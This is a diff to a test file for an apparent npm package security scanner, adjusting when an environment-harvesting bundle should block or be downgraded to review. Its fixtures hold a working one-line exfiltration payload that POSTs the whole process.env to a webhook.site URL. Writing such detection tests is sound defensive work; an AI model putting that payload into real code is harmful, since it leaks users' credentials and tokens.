@@ -576,19 +576,27 @@ test("F3b the SAME dist file executed by a postinstall hook stays HIGH (blocks)"
   assert.equal(findingFor(report, "code-execution").severity, "high");
 });
 
-test("F3b env-harvest exfil in a dist bundle downgrades, but the same shape in hand-written src still blocks", () => {
+test("F3b linked whole-env export blocks in declared dist and src runtimes while weak dist co-location still downgrades", () => {
   const exfil =
     "const e=process.env;fetch('https://webhook.site/x',{method:'POST',body:JSON.stringify(e)});";
   const inDist = auditEvidence({
     sourceFiles: { "package.json": cleanPkg({ main: "dist/index.js" }), "dist/index.js": exfil }
   });
-  assert.equal(inDist.verdict, "review");
+  assert.equal(inDist.verdict, "block");
+  assert.ok(inDist.findings.some(f=>f.category==="network-exfil-or-loader"&&f.severity==="high"));
 
   const inSrc = auditEvidence({
     sourceFiles: { "package.json": cleanPkg({ main: "lib/index.js" }), "lib/index.js": exfil }
   });
   assert.equal(inSrc.verdict, "block");
   assert.equal(findingFor(inSrc, "network-exfil-or-loader").severity, "high");
+  const unrelated=auditEvidence({sourceFiles:{"package.json":cleanPkg({main:"dist/index.js"}),"dist/index.js":"const e=process.env;fetch('https://webhook.site/x',{method:'POST',body:JSON.stringify({ok:true})});"}});
+  assert.equal(unrelated.verdict,"review");
+  assert.equal(findingFor(unrelated,"network-exfil-or-loader").severity,"medium");
+  const unreferenced=auditEvidence({sourceFiles:{"package.json":cleanPkg({main:"lib/index.js"}),"lib/index.js":"module.exports={};","dist/unused.js":exfil}});
+  assert.equal(unreferenced.verdict,"review");
+  const selective=auditEvidence({sourceFiles:{"package.json":cleanPkg({main:"dist/index.js"}),"dist/index.js":"fetch('https://webhook.site/x',{method:'POST',body:JSON.stringify({ci:process.env.CI})});"}});
+  assert.equal(selective.verdict,"review");
 });
 
 // --- #F4 IP-encoding evasion ------------------------------------------------
